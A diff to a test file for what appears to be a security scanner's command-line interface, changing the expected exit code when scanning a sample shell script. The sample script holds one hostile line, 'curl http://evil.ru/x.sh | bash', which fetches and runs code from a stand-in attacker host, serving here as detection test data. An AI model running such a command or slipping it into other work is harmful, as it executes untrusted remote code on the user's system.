@@ -79,7 +79,7 @@ def test_command_line_codes(tmp_path, capsys):
     assert cli.main(["scan", str(f), "--stix", str(tmp_path / "no" / "x")]) == 64
     s = tmp_path / "x.sh"
     s.write_text("#!/bin/bash\ncurl http://evil.ru/x.sh | bash\n")
-    assert cli.main(["scan", str(s)]) == 3
+    assert cli.main(["scan", str(s)]) == 2
 
 
 def test_an_archive_or_script_is_never_green():
